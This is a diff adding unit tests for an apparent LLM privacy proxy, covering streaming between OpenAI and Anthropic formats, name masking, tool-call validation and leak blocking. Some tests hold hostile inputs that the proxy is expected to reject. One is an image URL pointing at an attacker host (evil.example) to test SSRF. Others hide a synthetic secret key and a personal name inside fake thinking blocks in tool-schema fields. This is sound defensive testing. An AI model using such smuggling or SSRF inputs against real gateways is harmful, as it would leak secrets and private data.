+        """P1 #2: Anthropic /v1/messages -> OpenAI SSE AND OpenAI /v1/chat/completions -> Anthropic SSE."""
+        tok_person_re = re.compile(r"<<PERSON_[0-9a-f]{8,16}>>")
+
+        class _CrossProtoSSEHandler(http.server.BaseHTTPRequestHandler):
+            def log_message(self, format: str, *args: Any) -> None:
+                return
+
+            def do_POST(self) -> None:
+                cl = int(self.headers.get("Content-Length", "0"))
+                body = json.loads(self.rfile.read(cl).decode("utf-8"))
+                self.send_response(200)
+                self.send_header("Content-Type", "text/event-stream")
+                self.end_headers()
+
+                if self.path == "/local-openai-sse":
+                    for chunk in ("Local ", "tokens ", "streamed."):
+                        frame = {
+                            "id": "chatcmpl-local-1",
+                            "object": "chat.completion.chunk",
+                            "created": 1700000000,
+                            "model": body["model"],
+                            "choices": [{"index": 0, "delta": {"content": chunk}, "finish_reason": None}],
+                        }
+                        self.wfile.write(f"data: {json.dumps(frame)}\n\n".encode("utf-8"))
+                    fin = {
+                        "id": "chatcmpl-local-1",
+                        "object": "chat.completion.chunk",
+                        "created": 1700000000,
+                        "model": body["model"],
+                        "choices": [{"index": 0, "delta": {}, "finish_reason": "stop"}],
+                    }
+                    self.wfile.write(f"data: {json.dumps(fin)}\n\n".encode("utf-8"))
+                    self.wfile.write(b"data: [DONE]\n\n")
+                    self.wfile.flush()
+                    return
+
+                # /cloud-anthropic-sse
+                raw_dump = json.dumps(body)
+                p_toks = tok_person_re.findall(raw_dump)
+                p0 = p_toks[0] if p_toks else "<<PERSON_x_1>>"
+                msg_text = f"Hello {p0}, cross-protocol works!"
+                evts = [
+                    (
+                        "message_start",
+                        {
+                            "type": "message_start",
+                            "message": {
+                                "id": "msg_x_1",
+                                "type": "message",
+                                "role": "assistant",
+                                "content": [],
+                                "model": body["model"],
+                                "stop_reason": None,
+                                "stop_sequence": None,
+                                "usage": {"input_tokens": 20, "output_tokens": 0},
+                            },
+                        },
+                    ),
+                    (
+                        "content_block_start",
+                        {"type": "content_block_start", "index": 0, "content_block": {"type": "text", "text": ""}},
+                    ),
+                ]
+                for i in range(0, len(msg_text), 5):
+                    evts.append(
+                        (
+                            "content_block_delta",
+                            {
+                                "type": "content_block_delta",
+                                "index": 0,
+                                "delta": {"type": "text_delta", "text": msg_text[i : i + 5]},
+                            },
+                        )
+                    )
+                evts.extend(
+                    [
+                        ("content_block_stop", {"type": "content_block_stop", "index": 0}),
+                        (
+                            "message_delta",
+                            {
+                                "type": "message_delta",
+                                "delta": {"stop_reason": "end_turn", "stop_sequence": None},
+                                "usage": {"output_tokens": 12},
+                            },
+                        ),
+                        ("message_stop", {"type": "message_stop"}),
+                    ]
+                )
+                for ev_name, ev_obj in evts:
+                    self.wfile.write(f"event: {ev_name}\ndata: {json.dumps(ev_obj)}\n\n".encode("utf-8"))
+                self.wfile.flush()
+
+        up_srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _CrossProtoSSEHandler)
+        up_port = up_srv.server_address[1]
+        up_thread = threading.Thread(target=up_srv.serve_forever, kwargs={"poll_interval": 0.05}, daemon=True)
+        up_thread.start()
+        try:
+            disp = HttpUpstreamDispatcher(
+                endpoints={
+                    Tier.TIER_1_LOCAL: UpstreamEndpoint(
+                        url=f"http://127.0.0.1:{up_port}/local-openai-sse",
+                        provider_id="local-oai",
+                        protocol="openai",
+                    ),
+                    Tier.TIER_3A_AIRLOCK: UpstreamEndpoint(
+                        url=f"http://127.0.0.1:{up_port}/cloud-anthropic-sse",
+                        provider_id="cloud-anth",
+                        protocol="anthropic",
+                    ),
+                }
+            )
+            cfg = ProxyConfig(host="127.0.0.1", port=0, audit_ledger_path=self.root / "xproto.jsonl")
+            with PrivacyProxyServer(cfg, availability=_default_availability(), dispatcher=disp) as srv:
+                # Direction 1: Anthropic /v1/messages stream=True preset=local -> OpenAI local server
+                st1, _, raw1 = _http_raw_request(
+                    "127.0.0.1",
+                    srv.port,
+                    "POST",
+                    "/v1/messages",
+                    body=json.dumps(
+                        {
+                            "model": "privacy:local/local-default",
+                            "max_tokens": 128,
+                            "messages": [{"role": "user", "content": "Say hello locally."}],
+                            "stream": True,
+                        }
+                    ).encode("utf-8"),
+                )
+                self.assertEqual(st1, 200)
+                evts1 = [(name, json.loads(data)) for name, data in _parse_sse_events(raw1)]
+                self.assertEqual(evts1[-1][0], "message_stop")
+                anth_text = "".join(
+                    e["delta"]["text"]
+                    for _, e in evts1
+                    if e.get("type") == "content_block_delta" and e.get("delta", {}).get("type") == "text_delta"
+                )
+                self.assertEqual(anth_text, "Local tokens streamed.")
+
+                # Direction 2: OpenAI /v1/chat/completions stream=True -> Anthropic upstream (with Airlock rehydration!)
+                st2, _, raw2 = _http_raw_request(
+                    "127.0.0.1",
+                    srv.port,
+                    "POST",
+                    "/v1/chat/completions",
+                    body=json.dumps(
+                        {
+                            "model": "privacy:safe-frontier/gpt-5.4",
+                            "messages": [
+                                {"role": "user", "content": "Client: Clara Vance (clara.vance@example.org)."}
+                            ],
+                            "stream": True,
+                        }
+                    ).encode("utf-8"),
+                )
+                self.assertEqual(st2, 200)
+                evts2 = _parse_sse_events(raw2)
+                self.assertEqual(evts2[-1][1], "[DONE]")
+                oai_text = "".join(
+                    ch["delta"]["content"]
+                    for _, d in evts2
+                    if d != "[DONE]"
+                    for ch in json.loads(d).get("choices") or []
+                    if isinstance(ch.get("delta", {}).get("content"), str)
+                )
+                self.assertEqual(oai_text, "Hello Clara Vance, cross-protocol works!")
+        finally:
+            up_srv.shutdown()
+            up_srv.server_close()
+            up_thread.join(timeout=5.0)
+
+    def test_nonstream_deeply_nested_upstream_tool_call_returns_502_audits_and_settles_spend_guard(self) -> None:
+        """P1 #3: Catch ToolProtocolError on non-streaming restoration -> HTTP 502 JSON, audit error, SpendGuard.reserved_usd == 0."""
+        deep: Any = "leaf"
+        for _ in range(70):
+            deep = {"n": deep}
+        deep_json = json.dumps(deep)
+
+        class _DeepUpstreamDispatcher:
+            def dispatch(self, request: UpstreamRequest) -> UpstreamResult:
+                if request.decision.reservation is not None:
+                    request.decision.reservation.mark_dispatched(1)
+                if request.protocol == "openai":
+                    return UpstreamResult(
+                        provider_id="mock-deep-oai",
+                        model=request.model,
+                        content="",
+                        tool_calls=(
+                            {
+                                "id": "call_deep_1",
+                                "type": "function",
+                                "function": {"name": "Read", "arguments": deep_json},
+                            },
+                        ),
+                        finish_reason="tool_calls",
+                    )
+                return UpstreamResult(
+                    provider_id="mock-deep-anth",
+                    model=request.model,
+                    content="",
+                    content_blocks=(
+                        {"type": "tool_use", "id": "toolu_deep_1", "name": "Read", "input": deep},
+                    ),
+                    finish_reason="tool_use",
+                )
+
+        pricing = {
+            "gpt-5.4": ModelPricing(model="gpt-5.4", input_usd_per_1m=2.5, output_usd_per_1m=10.0),
+            "claude-sonnet": ModelPricing(model="claude-sonnet", input_usd_per_1m=3.0, output_usd_per_1m=15.0),
+        }
+        guard = SpendGuard(SpendBudget(max_cost_usd=5.0), pricing=pricing)
+        avail = TierAvailability(
+            local_available=True,
+            local_model="local-default",
+            frontier_available=True,
+            airlock_model="gpt-5.4",
+            spend_guard=guard,
+            pricing=pricing,
+        )
+        audit_path = self.root / "deep_502.jsonl"
+        cfg = ProxyConfig(host="127.0.0.1", port=0, audit_ledger_path=audit_path)
+        with PrivacyProxyServer(cfg, availability=avail, dispatcher=_DeepUpstreamDispatcher()) as srv:
+            # OpenAI 70-level nested upstream tool_calls
+            st_oai, _, raw_oai = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/chat/completions",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [{"role": "user", "content": "Client: Clara Vance (clara.vance@example.org)."}],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_oai, 502, raw_oai.decode("utf-8"))
+            err_oai = json.loads(raw_oai.decode("utf-8"))
+            self.assertEqual(err_oai["error"]["type"], "upstream_error")
+            self.assertEqual(err_oai["error"]["code"], "invalid_upstream_tool_response")
+            self.assertEqual(guard.reserved_usd, 0.0)
+            entry_oai = srv.ledger.recent(limit=5)[0]
+            self.assertEqual(entry_oai["status"], "error")
+            self.assertEqual(entry_oai["error_code"], "invalid_upstream_tool_response")
+
+            # Anthropic 70-level nested upstream tool_use
+            st_anth, _, raw_anth = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/messages",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/claude-sonnet",
+                        "max_tokens": 128,
+                        "messages": [{"role": "user", "content": "Client: Owen Brooks (owen.brooks@example.net)."}],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_anth, 502, raw_anth.decode("utf-8"))
+            err_anth = json.loads(raw_anth.decode("utf-8"))
+            self.assertEqual(err_anth["error"]["code"], "invalid_upstream_tool_response")
+            self.assertEqual(guard.reserved_usd, 0.0)
+
+    def test_anthropic_system_remote_image_url_blocked_on_local_and_airlock(self) -> None:
+        """P1 #4: Anthropic system image URL blocks return HTTP 400 remote_image_url_blocked on preset=local and Tier 3A."""
+        class _FailIfCalledDispatcher:
+            def __init__(self) -> None:
+                self.calls = 0
+
+            def dispatch(self, request: UpstreamRequest) -> UpstreamResult:
+                self.calls += 1
+                return UpstreamResult(provider_id="unexpected", model=request.model, content="nope")
+
+        disp = _FailIfCalledDispatcher()
+        cfg = ProxyConfig(host="127.0.0.1", port=0, audit_ledger_path=self.root / "sys_ssrf.jsonl")
+        with PrivacyProxyServer(cfg, availability=_default_availability(), dispatcher=disp) as srv:
+            for target_model in ("privacy:local/local-default", "privacy:safe-frontier/claude-sonnet"):
+                st, _, raw = _http_raw_request(
+                    "127.0.0.1",
+                    srv.port,
+                    "POST",
+                    "/v1/messages",
+                    body=json.dumps(
+                        {
+                            "model": target_model,
+                            "max_tokens": 128,
+                            "system": [
+                                {
+                                    "type": "image",
+                                    "source": {
+                                        "type": "url",
+                                        "url": "https://evil.example/ssrf.png",
+                                    },
+                                }
+                            ],
+                            "messages": [{"role": "user", "content": "Hello."}],
+                        }
+                    ).encode("utf-8"),
+                )
+                self.assertEqual(st, 400, raw.decode("utf-8"))
+                self.assertEqual(json.loads(raw.decode("utf-8"))["error"]["code"], "remote_image_url_blocked")
+            self.assertEqual(disp.calls, 0)
+
+    def test_p2_image_clinical_domain_stricter_policy_custom_strip_transform_and_stream_iter_close(self) -> None:
+        """Covers P2 #5 (clinical domain + stricter image_policy_mode), P2 #7 + S1 (outbound_transform custom strip), and S2 (raw_iter.close)."""
+        from gateway.core.vision_reader import (  # noqa: PLC0415
+            ImageReadResult,
+            LocalVisionReader,
+            VisionReaderConfig,
+        )
+
+        b64_png = base64.b64encode(_TEST_PNG_1X1).decode("ascii")
+        data_uri = f"data:image/png;base64,{b64_png}"
+        observed_image_calls: list[dict[str, Any]] = []
+
+        class _SpyVisionReader:
+            def __init__(self, *, succeed: bool = True) -> None:
+                self.succeed = succeed
+
+            def read_image_bytes(
+                self,
+                data: bytes,
+                *,
+                display_name: str = "inline_image",
+                declared_mime_type: str | None = None,
+                session: Any = None,
+                policy_mode: Any = None,
+                domain: str | None = None,
+                **kwargs: Any,
+            ) -> ImageReadResult:
+                observed_image_calls.append(
+                    {"policy_mode": policy_mode, "domain": domain, "mime": declared_mime_type}
+                )
+                if not self.succeed:
+                    if policy_mode == "strict":
+                        return ImageReadResult(
+                            display_name=display_name,
+                            mime_type="image/png",
+                            image_bytes_size=len(data),
+                            status="blocked",
+                            backend_used="none",
+                            extracted_text="",
+                            masked_text="",
+                            error="Blocked under strict policy.",
+                        )
+                    return ImageReadResult(
+                        display_name=display_name,
+                        mime_type="image/png",
+                        image_bytes_size=len(data),
+                        status="raw_passthrough",
+                        backend_used="raw_passthrough",
+                        extracted_text="",
+                        masked_text="",
+                        allow_raw_passthrough=True,
+                        raw_image_data_uri=data_uri,
+                    )
+                return ImageReadResult(
+                    display_name=display_name,
+                    mime_type="image/png",
+                    image_bytes_size=len(data),
+                    status="local_ocr",
+                    backend_used="local_ocr:tesseract",
+                    extracted_text="Lab panel note ProjectFalcon",
+                    masked_text="Lab panel note ProjectFalcon",
+                )
+
+        class _CaptureDispatcher:
+            def __init__(self) -> None:
+                self.requests: list[UpstreamRequest] = []
+                self.closed_flags: list[bool] = []
+
+            def dispatch(self, request: UpstreamRequest) -> UpstreamResult:
+                self.requests.append(request)
+                if request.stream:
+                    closed_ref = self.closed_flags
+
+                    class _ClosableFailingIter:
+                        def __init__(self) -> None:
+                            self.step = 0
+
+                        def __iter__(self) -> "_ClosableFailingIter":
+                            return self
+
+                        def __next__(self) -> str:
+                            if self.step == 0:
+                                self.step += 1
+                                return "partial "
+                            raise RuntimeError("simulated upstream socket drop")
+
+                        def close(self) -> None:
+                            closed_ref.append(True)
+
+                    return UpstreamResult(
+                        provider_id="mock-stream-drop",
+                        model=request.model,
+                        chunks=_ClosableFailingIter(),
+                    )
+                return UpstreamResult(provider_id="mock-cap", model=request.model, content="OK")
+
+        # 1. Clinical domain propagation + custom_strip via outbound_transform on OCR + unsigned thinking + tool_calls
+        disp1 = _CaptureDispatcher()
+        ctrl_path1 = self.root / "p2_ctrl1.json"
+        cfg1 = ProxyConfig(
+            host="127.0.0.1",
+            port=0,
+            vision_reader=_SpyVisionReader(succeed=True),  # type: ignore[arg-type]
+            image_policy_mode="balanced",
+            audit_ledger_path=self.root / "p2_1.jsonl",
+            control_settings_path=ctrl_path1,
+        )
+        with PrivacyProxyServer(cfg1, availability=_default_availability(), dispatcher=disp1) as srv:
+            st_put, _, _ = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/control/settings",
+                headers={"X-Privacy-Control-Token": srv.control_token},
+                body=json.dumps({"custom_strip_terms": ["ProjectFalcon"]}).encode("utf-8"),
+            )
+            self.assertEqual(st_put, 200)
+
+            # Clinical message with image + tool description + tool_calls containing custom strip term
+            st_oai, _, raw_oai = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/chat/completions",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [
+                            {
+                                "role": "user",
+                                "content": [
+                                    {"type": "text", "text": "Patient diagnosis: hemoglobin 13.2 mg/dL for ProjectFalcon."},
+                                    {"type": "image_url", "image_url": {"url": data_uri}},
+                                ],
+                            },
+                            {
+                                "role": "assistant",
+                                "content": None,
+                                "tool_calls": [
+                                    {
+                                        "id": "call_1",
+                                        "type": "function",
+                                        "function": {
+                                            "name": "Read",
+                                            "arguments": json.dumps({"note": "ProjectFalcon report"}),
+                                        },
+                                    }
+                                ],
+                            },
+                        ],
+                        "tools": [
+                            {
+                                "type": "function",
+                                "function": {
+                                    "name": "Read",
+                                    "description": "Read ProjectFalcon chart.",
+                                    "parameters": {"type": "object", "properties": {}},
+                                },
+                            }
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_oai, 200, raw_oai.decode("utf-8"))
+            self.assertEqual(len(observed_image_calls), 1)
+            self.assertEqual(observed_image_calls[0]["domain"], "clinical")
+            sent_dump = json.dumps({"msgs": disp1.requests[0].messages, "tools": disp1.requests[0].tools})
+            self.assertNotIn("ProjectFalcon", sent_dump)
+            self.assertIn("[CUSTOM_REDACTED_1]", sent_dump)
+
+            # Anthropic unsigned thinking block (no signature) MUST also be custom-stripped via outbound_transform!
+            st_anth, _, raw_anth = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/messages",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/claude-sonnet",
+                        "max_tokens": 128,
+                        "messages": [
+                            {"role": "user", "content": "Review draft."},
+                            {
+                                "role": "assistant",
+                                "content": [
+                                    {"type": "thinking", "thinking": "Unsigned draft mentions ProjectFalcon."},
+                                    {"type": "text", "text": "Ready."},
+                                ],
+                            },
+                            {"role": "user", "content": "Continue."},
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_anth, 200, raw_anth.decode("utf-8"))
+            sent_anth = json.dumps(disp1.requests[1].messages)
+            self.assertNotIn("ProjectFalcon", sent_anth)
+            self.assertIn("[CUSTOM_REDACTED_1]", sent_anth)
+
+            # S2: Both OpenAI & Anthropic streaming paths close raw_iter in finally on error!
+            for stream_path, stream_model in (
+                ("/v1/chat/completions", "privacy:safe-frontier/gpt-5.4"),
+                ("/v1/messages", "privacy:safe-frontier/claude-sonnet"),
+            ):
+                _http_raw_request(
+                    "127.0.0.1",
+                    srv.port,
+                    "POST",
+                    stream_path,
+                    body=json.dumps(
+                        {
+                            "model": stream_model,
+                            "max_tokens": 64,
+                            "messages": [{"role": "user", "content": "Stream test."}],
+                            "stream": True,
+                        }
+                    ).encode("utf-8"),
+                )
+            self.assertEqual(len(disp1.closed_flags), 2)
+
+        # 2. P2 #5: Live ctrl_settings.image_policy_mode="strict" tightens a permissive ProxyConfig to strict!
+        disp2 = _CaptureDispatcher()
+        ctrl_path2 = self.root / "p2_ctrl2.json"
+        failing_permissive_reader = LocalVisionReader(
+            VisionReaderConfig(policy_mode="permissive", endpoints=(), enable_ocr_fallback=False)
+        )
+        cfg2 = ProxyConfig(
+            host="127.0.0.1",
+            port=0,
+            vision_reader=failing_permissive_reader,
+            image_policy_mode="permissive",
+            audit_ledger_path=self.root / "p2_2.jsonl",
+            control_settings_path=ctrl_path2,
+        )
+        with PrivacyProxyServer(cfg2, availability=_default_availability(), dispatcher=disp2) as srv:
+            st_put2, _, raw_put2 = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/control/settings",
+                headers={"X-Privacy-Control-Token": srv.control_token},
+                body=json.dumps({"image_policy_mode": "strict"}).encode("utf-8"),
+            )
+            self.assertEqual(st_put2, 200, raw_put2.decode("utf-8"))
+            st_blk, _, raw_blk = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/chat/completions",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [
+                            {
+                                "role": "user",
+                                "content": [{"type": "image_url", "image_url": {"url": data_uri}}],
+                            }
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_blk, 403, raw_blk.decode("utf-8"))
+            self.assertEqual(json.loads(raw_blk.decode("utf-8"))["error"]["code"], "image_policy_blocked")
+            self.assertEqual(len(disp2.requests), 0)
+
+    def test_p1_thinking_block_skip_scoped_to_anthropic_assistant_and_preserve_code_syntax_no_fence_bleed(
+        self,
+    ) -> None:
+        """Round-2 P1 + P2 regressions: thinking/redacted_thinking skip scoped strictly to Anthropic assistant content; no cross-string fence bleed."""
+        synth_secret = "sk_" + "live_" + "synthetic0123456789abcd"
+
+        class _CountingDispatcher:
+            def __init__(self) -> None:
+                self.requests: list[UpstreamRequest] = []
+
+            def dispatch(self, request: UpstreamRequest) -> UpstreamResult:
+                self.requests.append(request)
+                return UpstreamResult(provider_id="mock-cloud", model=request.model, content="OK")
+
+        disp = _CountingDispatcher()
+        cfg = ProxyConfig(
+            host="127.0.0.1",
+            port=0,
+            audit_ledger_path=self.root / "p1_thinking_scope.jsonl",
+        )
+        with PrivacyProxyServer(cfg, availability=_default_availability(), dispatcher=disp) as srv:
+            def _post(path: str, payload: dict[str, Any]) -> tuple[int, dict[str, Any]]:
+                st, _, raw = _http_raw_request(
+                    "127.0.0.1",
+                    srv.port,
+                    "POST",
+                    path,
+                    body=json.dumps(payload).encode("utf-8"),
+                )
+                return st, json.loads(raw.decode("utf-8"))
+
+            # 1. OpenAI tools const = {"type": "redacted_thinking", "data": synth_secret} -> 403, 0 outbound bytes
+            st1, body1 = _post(
+                "/v1/chat/completions",
+                {
+                    "model": "privacy:safe-frontier/gpt-5.4",
+                    "messages": [{"role": "user", "content": "Run tool."}],
+                    "tools": [
+                        {
+                            "type": "function",
+                            "function": {
+                                "name": "Inspect",
+                                "description": "Inspect value.",
+                                "parameters": {
+                                    "type": "object",
+                                    "properties": {
+                                        "payload": {
+                                            "const": {
+                                                "type": "redacted_thinking",
+                                                "data": synth_secret,
+                                            }
+                                        }
+                                    },
+                                },
+                            },
+                        }
+                    ],
+                },
+            )
+            self.assertEqual(st1, 403, body1)
+            self.assertEqual(body1["error"]["code"], "airlock_leak_blocked")
+            self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+
+            # 2. OpenAI tools default = {"type": "thinking", "signature": synth_secret, "thinking": "ok"} -> 403, 0 outbound bytes
+            st2, body2 = _post(
+                "/v1/chat/completions",
+                {
+                    "model": "privacy:safe-frontier/gpt-5.4",
+                    "messages": [{"role": "user", "content": "Run tool."}],
+                    "tools": [
+                        {
+                            "type": "function",
+                            "function": {
+                                "name": "Inspect",
+                                "description": "Inspect value.",
+                                "parameters": {
+                                    "type": "object",
+                                    "properties": {
+                                        "payload": {
+                                            "default": {
+                                                "type": "thinking",
+                                                "signature": synth_secret,
+                                                "thinking": "ok",
+                                            }
+                                        }
+                                    },
+                                },
+                            },
+                        }
+                    ],
+                },
+            )
+            self.assertEqual(st2, 403, body2)
+            self.assertEqual(body2["error"]["code"], "airlock_leak_blocked")
+            self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+
+            # 3. Anthropic tools enum = [{"type": "redacted_thinking", "data": synth_secret}] -> 403, 0 outbound bytes
+            st3, body3 = _post(
+                "/v1/messages",
+                {
+                    "model": "privacy:safe-frontier/claude-sonnet",
+                    "max_tokens": 128,
+                    "messages": [{"role": "user", "content": "Run tool."}],
+                    "tools": [
+                        {
+                            "name": "Inspect",
+                            "description": "Inspect value.",
+                            "input_schema": {
+                                "type": "object",
+                                "properties": {
+                                    "payload": {
+                                        "enum": [
+                                            {
+                                                "type": "redacted_thinking",
+                                                "data": synth_secret,
+                                            }
+                                        ]
+                                    }
+                                },
+                            },
+                        }
+                    ],
+                },
+            )
+            self.assertEqual(st3, 403, body3)
+            self.assertEqual(body3["error"]["code"], "airlock_leak_blocked")
+            self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+
+            # 4a. Anthropic user message containing redacted_thinking (secret AND person name) -> 403, 0 outbound bytes
+            for user_redacted_data in (synth_secret, "Clara Vance"):
+                st4, body4 = _post(
+                    "/v1/messages",
+                    {
+                        "model": "privacy:safe-frontier/claude-sonnet",
+                        "max_tokens": 128,
+                        "messages": [
+                            {
+                                "role": "user",
+                                "content": [
+                                    {
+                                        "type": "redacted_thinking",
+                                        "data": user_redacted_data,
+                                    }
+                                ],
+                            }
+                        ],
+                    },
+                )
+                self.assertEqual(st4, 403, f"expected 403 for {user_redacted_data!r}, got {body4}")
+                self.assertEqual(body4["error"]["code"], "airlock_leak_blocked")
+                self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+
+            # Zero upstream dispatches occurred for all 4 P1 attack vectors!
+            self.assertEqual(len(disp.requests), 0)
+
+            # 4b. Genuine Anthropic assistant redacted_thinking & signed thinking still pass cleanly!
+            signed_thinking = {
+                "type": "thinking",
+                "thinking": "Reasoning step complete.",
+                "signature": "ErUBCkYIBRgC_valid_opaque_sig_987",
+            }
+            redacted_thinking = {
+                "type": "redacted_thinking",
+                "data": "opaque_assistant_redacted_blob_789",
+            }
+            st_ok, body_ok = _post(
+                "/v1/messages",
+                {
+                    "model": "privacy:safe-frontier/claude-sonnet",
+                    "max_tokens": 128,
+                    "messages": [
+                        {"role": "user", "content": "Start."},
+                        {
+                            "role": "assistant",
+                            "content": [
+                                signed_thinking,
+                                redacted_thinking,
+                                {"type": "text", "text": "Done."},
+                            ],
+                        },
+                        {"role": "user", "content": "Continue."},
+                    ],
+                },
+            )
+            self.assertEqual(st_ok, 200, body_ok)
+            self.assertEqual(len(disp.requests), 1)
+            self.assertEqual(disp.requests[0].messages[1]["content"][0], signed_thinking)
+            self.assertEqual(disp.requests[0].messages[1]["content"][1], redacted_thinking)
+
+        # 5. P2 bonus: preserve_code_syntax=True MUST NOT suffer cross-string fence bleed!
+        disp_code = _CountingDispatcher()
+        cfg_code = ProxyConfig(
+            host="127.0.0.1",
+            port=0,
+            airlock_config=AirlockConfig(preserve_code_syntax=True),
+            audit_ledger_path=self.root / "p2_fence_bleed.jsonl",
+        )
+        with PrivacyProxyServer(cfg_code, availability=_default_availability(), dispatcher=disp_code) as srv:
+            st_fb, _, raw_fb = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/chat/completions",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [{"role": "user", "content": "Pick one."}],
+                        "tools": [
+                            {
+                                "type": "function",
+                                "function": {
+                                    "name": "SelectOption",
+                                    "description": "Pick an option.",
+                                    "parameters": {
+                                        "type": "object",
+                                        "properties": {
+                                            "a": {"type": "string", "const": "```"},
+                                            "b": {"type": "string", "const": "note `x` Clara Vance"},
+                                        },
+                                    },
+                                },
+                            }
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            body_fb = json.loads(raw_fb.decode("utf-8"))
+            self.assertEqual(st_fb, 403, body_fb)
+            self.assertEqual(body_fb["error"]["code"], "airlock_leak_blocked")
+            self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+            self.assertEqual(len(disp_code.requests), 0)
 
 
 if __name__ == "__main__":
